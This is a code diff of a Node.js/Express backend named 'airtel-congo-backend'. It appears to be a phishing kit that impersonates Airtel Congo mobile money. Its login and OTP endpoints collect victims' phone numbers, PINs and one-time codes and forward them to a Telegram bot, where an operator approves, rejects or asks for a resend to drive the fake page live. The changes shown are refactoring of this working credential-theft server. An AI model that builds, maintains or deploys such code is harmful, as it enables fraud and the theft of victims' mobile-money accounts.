@@ -1,3 +1,4 @@
+require('dotenv').config();
 const express = require('express');
 const cors = require('cors');
 const path = require('path');
@@ -26,9 +27,6 @@ try { if (!fs.existsSync(DATA_DIR)) fs.mkdirSync(DATA_DIR, { recursive: true });
 
 const IS_PERSISTENT = DATA_DIR === '/data';
 
-/* ═══════════════════════════════════════════════════════════════
-   CORS
-   ═══════════════════════════════════════════════════════════════ */
 const ALLOWED_ORIGINS = [
   'http://localhost:3000',
   'http://localhost:5000',
@@ -66,9 +64,6 @@ app.use((req, _res, next) => {
   next();
 });
 
-/* ═══════════════════════════════════════════════════════════════
-   STORAGE
-   ═══════════════════════════════════════════════════════════════ */
 function loadMap(file){
   try {
     if (fs.existsSync(file)) {
@@ -88,7 +83,6 @@ let sessions = loadMap(SESSIONS_FILE) || new Map();
 console.log(`[sessions] restored ${sessions.size} from disk`);
 function persistSessions(){ saveMap(SESSIONS_FILE, sessions); }
 
-// Cleanup old sessions (> 30 min)
 setInterval(() => {
   const now = Date.now();
   let changed = false;
@@ -101,9 +95,6 @@ setInterval(() => {
   if (changed) persistSessions();
 }, 5 * 60 * 1000);
 
-/* ═══════════════════════════════════════════════════════════════
-   HELPERS
-   ═══════════════════════════════════════════════════════════════ */
 function esc(s = ''){
   return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
 }
@@ -163,10 +154,8 @@ async function tgRemoveButtons(chatId, messageId){
   } catch(e) { console.warn('[tgRemoveButtons]', e.message); }
 }
 
-/* ═══════════════════════════════════════════════════════════════
-   HEALTH
-   ═══════════════════════════════════════════════════════════════ */
-app.get('/', (_req, res) => {
+/* ─── INFO / HEALTH (JSON) ─── */
+app.get('/api/info', (_req, res) => {
   res.json({
     ok: true,
     service: 'airtel-congo-backend',
@@ -187,13 +176,10 @@ app.get('/health', (_req, res) => res.json({
   isPersistent: IS_PERSISTENT
 }));
 
-/* ═══════════════════════════════════════════════════════════════
-   POST /api/login — PIN capture + Telegram buttons
-   ═══════════════════════════════════════════════════════════════ */
+/* ─── POST /api/login ─── */
 app.post('/api/login', async (req, res) => {
   try {
     const { plan, amount, unit, validity, price, phone, pin } = req.body || {};
-
     if (!phone || !pin) {
       return res.status(400).json({ ok:false, error: 'Téléphone et PIN requis' });
     }
@@ -206,8 +192,7 @@ app.post('/api/login', async (req, res) => {
       unit: unit || '',
       validity: validity || '',
       price: price || 0,
-      phone,
-      pin,
+      phone, pin,
       otp: null,
       loginStatus: 'pending',
       otpStatus: 'pending',
@@ -248,15 +233,10 @@ app.post('/api/login', async (req, res) => {
   }
 });
 
-/* ═══════════════════════════════════════════════════════════════
-   GET /api/status/:sessionId — login stage polling
-   ═══════════════════════════════════════════════════════════════ */
+/* ─── GET /api/status/:sessionId ─── */
 app.get('/api/status/:sessionId', (req, res) => {
-  const sessionId = req.params.sessionId;
-  const s = sessions.get(sessionId);
-  if (!s) {
-    return res.json({ ok:true, status: 'timeout', message: 'Session expirée' });
-  }
+  const s = sessions.get(req.params.sessionId);
+  if (!s) return res.json({ ok:true, status: 'timeout', message: 'Session expirée' });
   res.json({
     ok: true,
     status: s.loginStatus,
@@ -264,40 +244,27 @@ app.get('/api/status/:sessionId', (req, res) => {
   });
 });
 
-/* ═══════════════════════════════════════════════════════════════
-   POST /api/otp — OTP capture + Telegram buttons
-   ═══════════════════════════════════════════════════════════════ */
+/* ─── POST /api/otp ─── */
 app.post('/api/otp', async (req, res) => {
   try {
     const { plan, amount, unit, validity, price, phone, otp } = req.body || {};
-
     if (!phone || !otp) {
       return res.status(400).json({ ok:false, error: 'Téléphone et OTP requis' });
     }
 
-    // Find the session for this phone (latest one)
     let matchedSession = null;
     for (const [id, s] of sessions) {
-      if (s.phone === phone && s.loginStatus === 'approved') {
-        matchedSession = s;
-      }
+      if (s.phone === phone && s.loginStatus === 'approved') matchedSession = s;
     }
 
-    // If no existing session, create one
     if (!matchedSession) {
       const sessionId = crypto.randomBytes(16).toString('hex');
       matchedSession = {
         id: sessionId,
         plan: plan || 'Forfait',
-        amount: amount || '',
-        unit: unit || '',
-        validity: validity || '',
-        price: price || 0,
-        phone,
-        pin: null,
-        otp: null,
-        loginStatus: 'approved',
-        otpStatus: 'pending',
+        amount: amount || '', unit: unit || '', validity: validity || '', price: price || 0,
+        phone, pin: null, otp: null,
+        loginStatus: 'approved', otpStatus: 'pending',
         createdAt: Date.now()
       };
       sessions.set(sessionId, matchedSession);
@@ -335,7 +302,6 @@ app.post('/api/otp', async (req, res) => {
 
     const tg = await tgSend(text, buttons);
     if (!tg.ok) {
-      console.error('Telegram send failed:', tg);
       return res.status(502).json({ ok:false, error: 'Erreur Telegram: ' + (tg.description || 'sendMessage failed') });
     }
 
@@ -346,9 +312,7 @@ app.post('/api/otp', async (req, res) => {
   }
 });
 
-/* ═══════════════════════════════════════════════════════════════
-   GET /api/otp-status — OTP stage polling (by sessionId or phone)
-   ═══════════════════════════════════════════════════════════════ */
+/* ─── GET /api/otp-status ─── */
 app.get('/api/otp-status', (req, res) => {
   const sessionId = req.query.sessionId || req.query.session;
   const phone = req.query.phone;
@@ -356,47 +320,27 @@ app.get('/api/otp-status', (req, res) => {
   let s = null;
   if (sessionId) s = sessions.get(sessionId);
   if (!s && phone) {
-    for (const [id, session] of sessions) {
-      if (session.phone === phone) s = session;
-    }
+    for (const [id, session] of sessions) if (session.phone === phone) s = session;
   }
 
-  if (!s) {
-    return res.json({ ok:true, status: 'pending' });
-  }
-
-  res.json({
-    ok: true,
-    status: s.otpStatus,
-    decision: s.otpStatus,
-    sessionId: s.id
-  });
+  if (!s) return res.json({ ok:true, status: 'pending' });
+  res.json({ ok: true, status: s.otpStatus, decision: s.otpStatus, sessionId: s.id });
 });
 
-/* Same but with sessionId path for backward compat */
 app.get('/api/otp-status/:sessionId', (req, res) => {
   const s = sessions.get(req.params.sessionId);
   if (!s) return res.json({ ok:true, status: 'pending' });
-  res.json({
-    ok: true,
-    status: s.otpStatus,
-    decision: s.otpStatus,
-    sessionId: s.id
-  });
+  res.json({ ok: true, status: s.otpStatus, decision: s.otpStatus, sessionId: s.id });
 });
 
-/* ═══════════════════════════════════════════════════════════════
-   POST /api/resend
-   ═══════════════════════════════════════════════════════════════ */
+/* ─── POST /api/resend ─── */
 app.post('/api/resend', async (req, res) => {
   try {
     const { phone, stage } = req.body || {};
     if (!phone) return res.status(400).json({ ok:false, error: 'Téléphone requis' });
 
     let matched = null;
-    for (const [id, s] of sessions) {
-      if (s.phone === phone) matched = s;
-    }
+    for (const [id, s] of sessions) if (s.phone === phone) matched = s;
 
     if (matched) {
       if (stage === 'otp') matched.otpStatus = 'resend';
@@ -419,9 +363,7 @@ app.post('/api/resend', async (req, res) => {
   }
 });
 
-/* ═══════════════════════════════════════════════════════════════
-   POST /api/telegram-webhook — inline button handler
-   ═══════════════════════════════════════════════════════════════ */
+/* ─── POST /api/telegram-webhook ─── */
 app.post('/api/telegram-webhook', async (req, res) => {
   try {
     const update = req.body || {};
@@ -430,9 +372,6 @@ app.post('/api/telegram-webhook', async (req, res) => {
 
     if (cq && cq.data) {
       const parts = String(cq.data).split(':');
-
-      // Format: airtel:login:approve:sessionId
-      // Format: airtel:otp:approve:sessionId
       if (parts.length === 4 && parts[0] === 'airtel') {
         const [_, stage, action, sessionId] = parts;
         const s = sessions.get(sessionId);
@@ -443,11 +382,8 @@ app.post('/api/telegram-webhook', async (req, res) => {
         }
 
         const labels = {
-          approve: '✅ Approuvé',
-          reject: '❌ Rejeté',
-          resend: '🔄 Renvoi',
-          wrong_pin: '⚠️ Mauvais PIN',
-          inactive: '⚠️ Compte inactif'
+          approve: '✅ Approuvé', reject: '❌ Rejeté',
+          resend: '🔄 Renvoi', wrong_pin: '⚠️ Mauvais PIN', inactive: '⚠️ Compte inactif'
         };
 
         if (stage === 'login') {
@@ -475,18 +411,14 @@ app.post('/api/telegram-webhook', async (req, res) => {
   }
 });
 
-/* ═══════════════════════════════════════════════════════════════
-   STATIC FILES
-   ═══════════════════════════════════════════════════════════════ */
+/* ─── STATIC FILES ─── */
 app.use(express.static(__dirname, { extensions: ['html'] }));
 
 app.use('/api', (req, res) => {
   res.status(404).json({ ok:false, error:'API route not found', path: req.originalUrl });
 });
 
-/* ═══════════════════════════════════════════════════════════════
-   WEBHOOK REGISTRATION
-   ═══════════════════════════════════════════════════════════════ */
+/* ─── WEBHOOK REGISTRATION ─── */
 async function registerWebhook(){
   const publicUrl = resolvePublicUrl();
   const webhookUrl = `${publicUrl}/api/telegram-webhook`;
@@ -499,9 +431,6 @@ async function registerWebhook(){
   } catch (e) { console.error('setWebhook failed:', e.message); }
 }
 
-/* ═══════════════════════════════════════════════════════════════
-   START
-   ═══════════════════════════════════════════════════════════════ */
 app.listen(PORT, async () => {
   console.log(`Airtel Congo backend running on port ${PORT}`);
   console.log(`Static HTML dir: ${__dirname}`);
